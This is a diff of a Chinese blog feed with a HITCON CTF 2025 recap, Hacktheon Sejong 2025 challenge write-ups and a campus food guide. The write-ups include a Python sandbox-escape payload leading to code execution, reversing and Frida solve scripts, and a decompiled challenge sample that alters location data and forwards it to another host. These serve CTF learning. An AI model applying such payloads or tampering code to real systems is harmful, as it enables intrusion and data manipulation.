+&lt;img src=&quot;image-6.png&quot; alt=&quot;image-6.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-7.png&quot; alt=&quot;image-7.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;然後這個解法應該是 unintended，就這樣順便解掉 revenge 題了&lt;br /&gt;
+爽賺&lt;/p&gt;
+&lt;h4&gt;Result&lt;/h4&gt;
+&lt;p&gt;初賽竹狐是最高分的台灣隊伍，也是世界第十三名&lt;br /&gt;
+成功進入實體交流賽🥳，另外三隊也都是老熟人了&lt;br /&gt;
+除了透過初賽晉級以外，AIS3 會另外推薦 2 隊直接進入決賽&lt;br /&gt;
+結果我在賽後收到推薦了，超虧&lt;br /&gt;
+後來 AIS3 推薦的兩隊是 Blue Goblin 跟 10F，其實約等於初賽第五名的隊伍拆成兩隊，意外地超級公平&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-8.png&quot; alt=&quot;image-8.png&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;HITCON CTF 決賽&lt;/h2&gt;
+&lt;p&gt;時至今日，我還是不知道能不能把這個實體交流賽稱為 HITCON 決賽（因為沒有外國隊伍）&lt;br /&gt;
+但講決賽聽起來比實體交流賽厲害，雖然有些彆扭我還是要叫他決賽 :D&lt;/p&gt;
+&lt;p&gt;這次決賽是 belluminar + esports 賽制，簡單來說就是隊伍互相出題互相解&lt;br /&gt;
+然後主辦單位會額外出題讓隊伍跟隊伍之間單挑，很像電競比賽&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-9.png&quot; alt=&quot;image-9.png&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;我們出的題目&lt;/h3&gt;
+&lt;p&gt;這邊幾乎都是隊友做的，拿其中一個隊友的特選故事改編，弄了一個 galgame 超好笑，但我怕被告就不講細節了&lt;/p&gt;
+&lt;p&gt;之前做&lt;a href=&quot;https://store.steampowered.com/app/2446190/_Adventure_of_Roger/&quot;&gt;晨晨力量人&lt;/a&gt;的時候剛好也是用 &lt;a href=&quot;https://zh.wikipedia.org/zh-tw/%E5%90%89%E9%87%8C%E5%90%89%E9%87%8C&quot;&gt;krkr&lt;/a&gt;-like 的腳本引擎，所以有去幫忙寫了一段遊戲的劇情腳本
+&lt;img src=&quot;image-10.png&quot; alt=&quot;image-10.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;想看完整題目的話可以看 &lt;a href=&quot;https://iancmd.dev/posts/cybersecurity/ctf/hitcon-exhibition-ctf-2025/&quot;&gt;ian 的 blog&lt;/a&gt;&lt;/p&gt;
+&lt;h3&gt;no-call-revenge-revenge&lt;/h3&gt;
+&lt;p&gt;yet another &lt;a href=&quot;https://vincent55.tw/&quot;&gt;vincent55&lt;/a&gt; 出的 pyjail 題目&lt;/p&gt;
+&lt;p&gt;看這題的時候剛好同事（傳說中的 Mow 跟 YK）在旁邊，所以就一起看&lt;br /&gt;
+這樣我四捨五入也算是跟 Balsn 還有 Double Sigma 打過比賽了吧&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;#!/usr/local/bin/python3
+
+import unicodedata
+print(open(__file__).read())
+expr = unicodedata.normalize(&quot;NFKC&quot;, input(&quot;&amp;gt; &quot;))
+
+if &quot;._&quot; in expr:
+    raise NameError(&quot;no __ %r&quot; % expr)
+
+if any([x in &quot;([&apos;\&quot;+-*/ ])&quot; for x in expr]):
+    raise NameError(&quot;no ([&apos;\&quot;+-*/ ]) %r&quot; % expr)
+
+# no breakpoint for you :&amp;gt;
+if &quot;breakpoint&quot; in expr:
+    raise NameError(&quot;no breakpoint %r&quot; % expr)
+
+eval(expr)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;這題把之前在 AIS3 pre-exam 的 &lt;a href=&quot;https://github.com/Vincent550102/My-CTF-Challenge/blob/main/AIS3-preexam/2025/Readme.md&quot;&gt;nocall-revenge&lt;/a&gt; 多 ban 了 breakpoint&lt;/p&gt;
+&lt;p&gt;可以用 nocall-revenge 提到的做法用 for 把沒被 ban 的運算子蓋掉，而且一次蓋兩個成 eval 跟 input
+之後就可以直接 import os RCE&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;{0	for	help.	__class__.	__xor__	in{eval}}	and
+{0	for	help.	__class__.	__invert__	in{input}}	and
+help^~help
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;Silent-Sync&lt;/h3&gt;
+&lt;p&gt;Gemini 直接解掉了，超級無敵爽&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-11.png&quot; alt=&quot;image-11.png&quot; /&gt;&lt;/p&gt;
+&lt;h3&gt;HITCON University &quot;SIP&quot; System Challenge&lt;/h3&gt;
+&lt;p&gt;黑箱題，&lt;a href=&quot;https://xtrimi.xyz/&quot;&gt;Xtrimi&lt;/a&gt; 跟 &lt;a href=&quot;https://albert5888.github.io/&quot;&gt;albert5888&lt;/a&gt; 發現可以用 sqli 愉快的拿到 fake flag
+&lt;a href=&quot;https://blog.ching367436.me/&quot;&gt;Ching&lt;/a&gt; 發現這台主機有跑 &lt;a href=&quot;https://zh.wikipedia.org/zh-tw/%E5%B0%8D%E8%A9%B1%E5%95%9F%E5%8B%95%E5%8D%94%E5%AE%9A&quot;&gt;SIP&lt;/a&gt;&lt;/p&gt;
+&lt;p&gt;&lt;a href=&quot;https://xtrimi.xyz/&quot;&gt;Xtrimi&lt;/a&gt; 戳到連上 sip 的方法
+&lt;img src=&quot;image-12.png&quot; alt=&quot;image-12.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;a href=&quot;https://xtrimi.xyz/&quot;&gt;Xtrimi&lt;/a&gt; 繼續發力，發現連上之後按 &lt;code&gt;*&lt;/code&gt; 輸入 1024 可以進入下一階段解 RSA&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-13.png&quot; alt=&quot;image-13.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-14.png&quot; alt=&quot;image-14.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;送出答案的時候，超過十個按鈕會被截斷，可以推測答案是 9 位數字 + &lt;code&gt;#&lt;/code&gt; 送出鍵 或 10 位數字&lt;/p&gt;
+&lt;p&gt;於是 &lt;a href=&quot;https://asia-hokak.github.io/&quot;&gt;Dr.Dog&lt;/a&gt; 開始不停嘗試各種可能性，但都解不出來&lt;/p&gt;
+&lt;p&gt;最後我在凌晨兩點通靈出來了，送 &lt;code&gt;65#&lt;/code&gt; 就能拿到 flag&lt;br /&gt;
+我記得解完這題之後我跑去寫學校作業寫到早上五點，也是很有生活了
+&lt;img src=&quot;image-15.png&quot; alt=&quot;image-15.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;解完直接找出題者呂老闆抱怨，但有一說一 SIP 蠻有趣的&lt;/p&gt;
+&lt;h3&gt;Driver Killer&lt;/h3&gt;
+&lt;p&gt;給了一台 VM 跟沒權限讀的 flag.txt&lt;br /&gt;
+提權到 NT SYSTEM 之後（忘記那時候怎麼提的，但蠻簡單）&lt;br /&gt;
+再去看 flag.txt 會發現是一個爛掉的 flag&lt;br /&gt;
+印象中大概長這樣 &lt;code&gt;hitcon{http://xxxx.xxx/chat XXXXXXX}&lt;/code&gt;，總之看起來後半段是加密過的，前面 URL 我想說是 rickroll 之類的東西就沒看，逛了一下沒看到甚麼可疑的 Driver，就放棄了&lt;/p&gt;
+&lt;p&gt;後來 &lt;a href=&quot;https://albert5888.github.io/&quot;&gt;albert5888&lt;/a&gt; 說那個 URL 就是第二關，過去打 prompt injection 就好了 = =&lt;/p&gt;
+&lt;h3&gt;Esports - Android 計步器&lt;/h3&gt;
+&lt;p&gt;少數可以整組一起參加的 Esports 題，這題是一個計步器的 apk，搖晃手機就可以加分
+現場一堆人在那邊搖手機，非常抽象&lt;/p&gt;
+&lt;p&gt;直覺的思路是去看加分的邏輯然後直接打 request，我拆了 apk 之後發現加分的邏輯有點複雜，但單挑賽分秒必爭沒時間逆向&lt;br /&gt;
+所以反手打開 android interpreter，結果甚麼封包都攔不到，太久沒用不知道環境什麼時候爛掉的，隊友看起來也沒人會 android&lt;/p&gt;
+&lt;p&gt;只好改變思路把 anti-debug patch 掉，再用模擬器轉
+&lt;img src=&quot;image-17.png&quot; alt=&quot;image-17.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;patch 完之後 &lt;a href=&quot;https://asia-hokak.github.io/&quot;&gt;Dr.Dog&lt;/a&gt; 發現可以 patch 一下頻率限制&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-18.png&quot; alt=&quot;image-18.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;但這個時候已經結束了，幸好第三名沒被淘汰&lt;br /&gt;
+奪冠熱門&lt;a href=&quot;https://nckuctf.org/&quot;&gt;牛肉湯&lt;/a&gt;也因為這題進到敗者組&lt;/p&gt;
+&lt;h3&gt;Esports - 貓咪大戰爭&lt;/h3&gt;
+&lt;p&gt;一個 Rust 版網頁貓咪大戰爭，總之可以 race condition 做 underflow 拿無限金錢&lt;br /&gt;
+可惜這題是單挑題，雖然我寫完 exploit 了但 Esports 題只有台上的人可以打&lt;br /&gt;
+把腳本傳給隊友的話應該就算作弊了
+...
+只好飲恨看著隊友用手打贏對面的腳本（？&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-16.png&quot; alt=&quot;image-16.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;a href=&quot;https://iancmd.dev/&quot;&gt;ian&lt;/a&gt; 奇蹟般地用手打贏之後我們就進 Esports 決賽了&lt;br /&gt;
+決賽是點餅乾遊戲的逆向題，&lt;a href=&quot;https://naup.mygo.tw/&quot;&gt;Naup&lt;/a&gt; 還在逆向的時候&lt;br /&gt;
+對面 10F 反手就掏出連點器直接奪冠（用魔法打敗魔法.jpg）&lt;/p&gt;
+&lt;h2&gt;HITCON Cyber Range 決賽 (as staff)&lt;/h2&gt;
+&lt;p&gt;其實這次到現場並不是以 CTF 參賽選手的身分，而是 Cyber Range 的 STAFF 😎（歡迎加入 TRAPA）&lt;br /&gt;
+我出了兩道題目也做了視覺化，所以需要待在現場以免出問題&lt;br /&gt;
+但題目內容應該沒辦法說就是了，這邊會紀錄一些其他東西&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-19.png&quot; alt=&quot;image-19.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;當 staff 的好處之一就是可以跟老闆 ddaa 一起住飯店，爽度不亞於讓 agent 自動解題目&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-20.png&quot; alt=&quot;image-20.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;這次視覺化是從去年的版本改的，改掉了一些令人詬病的問題&lt;br /&gt;
+加入了廣受好評的遙控功能，現在甚至還能噴火&lt;br /&gt;
+如果你想花 100 億之類的買下視覺化的話可以聯絡我們老闆
+&lt;img src=&quot;image-21.png&quot; alt=&quot;image-21.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;幸好我負責的部分都沒出事，就在旁邊打了兩天的 CTF ㄏㄏ&lt;br /&gt;
+會場旁邊還有一些社群的攤位，當然也有免費食物，乞丐超人再次要到飯&lt;/p&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;拿了第一名&lt;br /&gt;
+開心開心開心，超扯超扯超扯&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-22.png&quot; alt=&quot;image-22.png&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;感覺還是挺勵志的，我這種沒甚麼料的人還是可以靠大戰隊拿到第一名&lt;br /&gt;
+實在是德不配位，希望總有一天能變成很強的人🙏&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Fun fact 1: 2024 和 2025 年 Cake 的四個成員都有參加 HITCON CTF 但 Cake 的隊名沒有以任何形式出現過 QQ&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Fun fact 2: 頒獎時我們是第二名，事後才發現分數算錯了其實是第一名，所以圖片中我們是拿第二名的板子&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Fun fact 3: 頒獎時 10F 是第一名，但大家都以為會是牛肉湯，當時氣氛超級微妙&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Fun fact 4: 在走道聊天遇到蕭老師跟寬寬，和他們說我在竹狐，他們看起來頗驚訝竹狐不是純交大戰隊，突然有種叛國的背德感&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Fun fact 5: 坐電梯其實是站電梯&lt;/em&gt;&lt;/p&gt;
+</content:encoded></item><item><title>Hacktheon Sejong 2025 Write-up 與心得</title><link>https://flydragonw.github.io/posts/hacktheon_2025/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/hacktheon_2025/</guid><description>Write-up of Bacode/Bridge/I love reversing/Shadow of the System/Watch/Hidden message</description><pubDate>Sat, 26 Apr 2025 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.hacktheon_2025&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;Hacktheon Sejong 據說是韓國版的金盾獎，看到前年很多人飛韓國參加就一直蠻想打的&lt;br /&gt;
+因為限制只有大學生能夠參賽，所以是第一次參加，也就代表 Cake 的好隊友們不能陪我打了 QQ&lt;br /&gt;
+這次跟 albert、呂老闆、slash（他去打黑客松了，嚴厲斥責） 一起打，最後是第 42 名。&lt;em&gt;註：前 10 名可以去韓國打決賽&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;順帶一提，國籍可以填 Taiwan，填 ROC 的話國旗會是 China&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;%E8%9E%A2%E5%B9%95%E6%93%B7%E5%8F%96%E7%95%AB%E9%9D%A2%202025-04-26%20170902.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;防雷寫在前面：這篇 Write-up 都是 20+ solve 的水題，且大量使用 LLM，想看更完整的解答可以等 牛肉湯 / I&apos;m down QQ / 吉娃娃 的 Write-up&lt;/p&gt;
+&lt;h2&gt;賽制&lt;/h2&gt;
+&lt;ul&gt;
+&lt;li&gt;Jeopardy&lt;/li&gt;
+&lt;li&gt;分數線性降低、無首殺分&lt;/li&gt;
+&lt;li&gt;分為 Advanced 組和 Beginner 組，題目似乎相同&lt;/li&gt;
+&lt;li&gt;題目分階段解鎖，解掉當前階段任一題目就會開放下一階段的題目&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2&gt;Reverse&lt;/h2&gt;
+&lt;h3&gt;Barcode&lt;/h3&gt;
+&lt;blockquote&gt;
+&lt;p&gt;ELF 會讀入一個 hex-string 並根據 hex-string 輸出 &apos;*&apos; 和 &apos; &apos; 組成的圖形，給輸出檔案要求回推原始輸入&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;範例：&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;❯ ./barcode 0x1111111122222222
+ *   *  
+ *   *  
+ *   *  
+ *   *  
+*   *   
+*   *   
+*   *   
+*   *   
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;乖乖打開 IDA 逆，總之關鍵在這
+&lt;img src=&quot;image.png&quot; alt=&quot;alt text&quot; /&gt;
+輸入的 hex-string 會被切成每 8 個 bytes 一組，分別代表 8x8 的 Block，除了第 0 個 Block 以外，對每個 Block 都先 XOR -1 (就是 NOT) 再和前一個 Block 做一次 xor，最後根據每個 bit 輸出結果&lt;/p&gt;
+&lt;p&gt;逆完把邏輯丟給 ChatGPT 再修一下 Spec 就能生出解題腳本了&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;import sys 
+MASK = 0xFFFFFFFFFFFFFFFF  
+def slurp_blocks(stdin_lines): 
+    rows = [ln.rstrip(&apos;\n&apos;) for ln in stdin_lines if len(ln.rstrip(&apos;\n&apos;)) == 8] 
+    return [rows[i:i + 8] for i in range(0, len(rows), 8)] 
+ 
+def block_to_int(block): 
+    v = 0 
+    for r in range(8): 
+        for c in range(8): 
+            if block[r][c] == &apos;*&apos;: 
+                v |= 1 &amp;lt;&amp;lt; (r * 8 + c) 
+    return v 
+ 
+def recover_orig(out_blocks): 
+    orig = [out_blocks[0]] 
+    for i in range(1, len(out_blocks)): 
+        orig.append(((~out_blocks[i]) &amp;amp; MASK) ^ orig[i-1]) 
+    return orig 
+
+def main(): 
+    out_blocks = [block_to_int(b) for b in slurp_blocks(sys.stdin)] 
+ 
+    orig = recover_orig(out_blocks) 
+    hex_string = &apos;0x&apos; + &apos;&apos;.join(f&apos;{v:016x}&apos; for v in orig) 
+    print(hex_string) 
+ 
+if __name__ == &apos;__main__&apos;: 
+    main()
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;Bridge&lt;/h3&gt;
+&lt;blockquote&gt;
+&lt;p&gt;apk 裡有 encode 跟 decode 能 call，給 encode 過的結果，flag 是 decode 的結果&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;看到 apk 就拿出 android 死人三件套&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;jadx&lt;/li&gt;
+&lt;li&gt;apktool&lt;/li&gt;
+&lt;li&gt;frida&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;這次只用到 jadx 跟 frida 而已&lt;br /&gt;
+從 Mainactivity 往上追&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-1.png&quot; alt=&quot;alt text&quot; /&gt;
+&lt;img src=&quot;image-2.png&quot; alt=&quot;alt text&quot; /&gt;
+&lt;img src=&quot;image-3.png&quot; alt=&quot;alt text&quot; /&gt;
+追到最後會發現 load 一個 Library
+&lt;img src=&quot;image-4.png&quot; alt=&quot;alt text&quot; /&gt;
+要逆這個光聽就覺得麻煩了，所以還是動態解就好&lt;/p&gt;
+&lt;p&gt;把 Frida server 推到模擬器上面待機之後&lt;br /&gt;
+Attach 並執行腳本 call decode 就好了&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;frida -U -p &amp;lt;bridge_pid&amp;gt; -l .\solve.js
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;Java.perform(function() {
+    var BridgeLib = Java.use(&apos;com.hacktheon.bridge.BridgeLib&apos;);
+    console.log(&apos;Hooked&apos;);
+
+    var enc = &quot;4658hg76&amp;lt;h85eed73ihghidi8ehf&amp;lt;78;&quot;;
+    var decoded = BridgeLib.decode(enc);
+    console.log(&apos;Flag: &apos; + decoded);
+});
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h3&gt;I love reversing&lt;/h3&gt;
+&lt;blockquote&gt;
+&lt;p&gt;Pyinstaller 打包的 exe 檔，做了甚麼不重要&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;自從上次打 EOF Final 被 pyc 坑慘之後就一直記著這個西方神秘網站 &lt;a href=&quot;https://pylingual.io/&quot;&gt;PyLingual&lt;/a&gt; 再搭配 &lt;a href=&quot;https://github.com/extremecoders-re/pyinstxtractor&quot;&gt;pyinstxtractor&lt;/a&gt; 就能解了&lt;/p&gt;
+&lt;p&gt;先用 pyinstxteactor 拆出 .pyc 檔案，再用 PyLingual 還原回 Python 檔&lt;/p&gt;
+&lt;p&gt;根據題目說明可以知道 flag 就是 &lt;code&gt;2.593627&lt;/code&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;# Decompiled with PyLingual (https://pylingual.io)
+# Internal filename: infect.py
+# Bytecode version: 3.12.0rc2 (3531)
+# Source timestamp: 1970-01-01 00:00:00 UTC (0)
+
+import requests
+from flask import Flask, request, jsonify
+app = Flask(__name__)
+
+def infect(location_data):
+    location_data[&apos;latitude&apos;] += 2.593627
+    location_data[&apos;longitude&apos;] += 2.593627
+    return location_data
+
+@app.route(&apos;/location_data&apos;, methods=[&apos;POST&apos;])
+def location_data():
+    location_data = request.json
+    print(&apos;Received data from attack instruction PC:&apos;, location_data)
+    location_data = infect(location_data)
+    url = &apos;http://192.168.101.101:4653/location_data&apos;
+    response = requests.post(url, json=location_data)
+    print(&apos;Response from ship node:&apos;, response.text)
+    return jsonify({&apos;message&apos;: &apos;Data forwarded to ship node successfully!&apos;})
+if __name__ == &apos;__main__&apos;:
+    app.run(host=&apos;0.0.0.0&apos;, port=4653)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h2&gt;Forensics&lt;/h2&gt;
+&lt;h3&gt;Shadow of the System&lt;/h3&gt;
+&lt;blockquote&gt;
+&lt;p&gt;給了一個 SYSTEM 檔案，要求找到可疑行為後印出的字串&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;用 RegExp.exe 可以在 ControlSet001 底下找到很多 Service，根本看不完&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-5.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;查 cmd.exe 也一堆&lt;br /&gt;
+最後從題目敘述通靈搜 backdoor 找到了&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-6.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;註：有試過直接 grep 找不到，後來發現要搜 unicode&lt;/em&gt;&lt;/p&gt;
+&lt;h3&gt;Watch&lt;/h3&gt;
+&lt;blockquote&gt;
+&lt;p&gt;給了 Cache0000.bin 要還原出當時 RDP notepad 寫的字串&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;可以用 &lt;a href=&quot;https://github.com/ANSSI-FR/bmc-tools&quot;&gt;BMC-Tool&lt;/a&gt;&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;python3 bmc-tools/bmc-tools.py -s rdp/Cache0000.bin -d output -b
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;可以找到這個&lt;br /&gt;
+&lt;img src=&quot;image-7.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;註： &lt;code&gt;-b&lt;/code&gt; 可以自動拼成大圖&lt;/em&gt;&lt;/p&gt;
+&lt;h3&gt;Hidden message&lt;/h3&gt;
+&lt;blockquote&gt;
+&lt;p&gt;給張圖，要找隱藏訊息&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;&lt;a href=&quot;https://georgeom.net/StegOnline/upload&quot;&gt;StegOnline&lt;/a&gt; 可以簡單解掉&lt;br /&gt;
+Extract LSB 就可以看到 flag
+&lt;img src=&quot;image-8.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;感覺下次可以報 Advanced，好像比較容易進決賽&lt;/p&gt;
+&lt;p&gt;唉真的越來越菜，要多打一點 CTF 了&lt;br /&gt;
+拜託揪我&lt;/p&gt;
+</content:encoded></item><item><title>台大資工大一上修膳心得</title><link>https://flydragonw.github.io/posts/ntucsie_experience_1/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/ntucsie_experience_1/</guid><description>2024 9 月到 12 月開學後的一些瑣事</description><pubDate>Sat, 01 Feb 2025 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.ntucsie_experience_1&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;⚠️本人文筆極差，文學造詣比較好的同學拜託別看，怕你看到中風⚠️&lt;/p&gt;
+&lt;p&gt;看到大家都在發修課心得，搞得我心癢癢的也想寫&lt;br /&gt;
+尤其現在網路上查的到的修課心得全都是電神寫的，每個 GPA 都超高，實在迫切需要一篇真正的普通人寫的心得&lt;br /&gt;
+但後來想想，看個學渣大談修課實在沒啥意思，不如就來分享吃飯跟生活上的心得吧 &amp;gt;.0&lt;/p&gt;
+&lt;h2&gt;修膳心得&lt;/h2&gt;
+&lt;p&gt;根據不同價格帶分享一些喜歡的店，希望拋磚引玉看到其他人分享修膳心得。&lt;/p&gt;
+&lt;h3&gt;0 ~ 100 元&lt;/h3&gt;
+&lt;h4&gt;i珍食 &amp;amp; 友善食光&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：S&lt;/li&gt;
+&lt;li&gt;地點：各大超商&lt;/li&gt;
+&lt;li&gt;推薦餐點：通常 越少見=越好吃&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;這個價格帶不用多想了，超商的乞丐食品是我們能吃到最頂的食物。&lt;br /&gt;
+水源宿舍附近就有四間超商，抓好時機去的話不太需要擔心買不到的問題&lt;/p&gt;
+&lt;h4&gt;五九麵館&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：A&lt;/li&gt;
+&lt;li&gt;地點：公館跟 118 巷都有&lt;/li&gt;
+&lt;li&gt;推薦餐點：五九乾麵&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;80 塊一碗，有菜有肉還好吃系列&lt;br /&gt;
+不過通常人很多而且資工系學生也很多，吃個飯到處是熟面孔，I 人慎入&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;二八麵堂&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：B&lt;/li&gt;
+&lt;li&gt;地點：118 巷&lt;/li&gt;
+&lt;li&gt;推薦餐點：肉麻麵&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;五九吃膩之後終究需要其他麵店&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-1.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;學餐&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：B&lt;/li&gt;
+&lt;li&gt;地點：小福樓&lt;/li&gt;
+&lt;li&gt;推薦餐點：摩斯 99 元套餐&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;不得不說，台大學餐真的蠻拉的，而且評價普遍兩極&lt;br /&gt;
+除了小福的 99 元摩斯漢堡套餐！我都偷溜進普通邊吃邊旁聽，生活美滋滋&lt;/p&gt;
+&lt;h3&gt;100 ~ 200 元&lt;/h3&gt;
+&lt;h4&gt;祥滿速食餐坊&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：A&lt;/li&gt;
+&lt;li&gt;地點：水源市場&lt;/li&gt;
+&lt;li&gt;推薦餐點：海鮮火鍋&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;買烤布蕾的時候可以順便吃&lt;br /&gt;
+料滿滿的海鮮火鍋，湯都是海鮮的清甜&lt;br /&gt;
+不過畢竟在市場裡，環境不算乾淨&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-12.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;阿孟石碗燒河粉&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：A&lt;/li&gt;
+&lt;li&gt;地點：118 巷&lt;/li&gt;
+&lt;li&gt;推薦餐點：石碗燒牛肉河粉&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;這輩子吃過最好吃的牛肉河粉。&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-7.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;容城麻辣mini火鍋&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：A&lt;/li&gt;
+&lt;li&gt;地點：汀洲路&lt;/li&gt;
+&lt;li&gt;推薦餐點：火鍋&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;人情味十足的小火鍋，180 一鍋算公道價了&lt;br /&gt;
+這家有王子麵吃到飽，killer 級品項，其他同價位小火鍋都是白飯吃到飽&lt;br /&gt;
+鍋in跟唐老鴨都蠻值得去的，但我喜歡吃泡麵&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-2.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;築本屋&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：A&lt;/li&gt;
+&lt;li&gt;地點：公館捷運站&lt;/li&gt;
+&lt;li&gt;推薦餐點：豬排定食&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;同學推薦的優質餐廳，180 就能吃到日式定食&lt;br /&gt;
+跟有優惠的福勝亭差不多價位，小菜可以續
+&lt;img src=&quot;image-11.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;好吃好吃牛排&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：A&lt;/li&gt;
+&lt;li&gt;地點：公館&lt;/li&gt;
+&lt;li&gt;推薦餐點：學生牛排&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;生菜、麻辣鴨血、肉燥吃到飽，比附近自助吧吃到飽的爽一點&lt;br /&gt;
+圖片是他們的威靈頓牛排但學生牛排才是最頂的&lt;/p&gt;
+&lt;p&gt;&lt;img src=&quot;image-5.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+&lt;h4&gt;生魚飯&lt;/h4&gt;
+&lt;ul&gt;
+&lt;li&gt;評級：B&lt;/li&gt;
+&lt;li&gt;地點：公館&lt;/li&gt;
+&lt;/ul&gt;
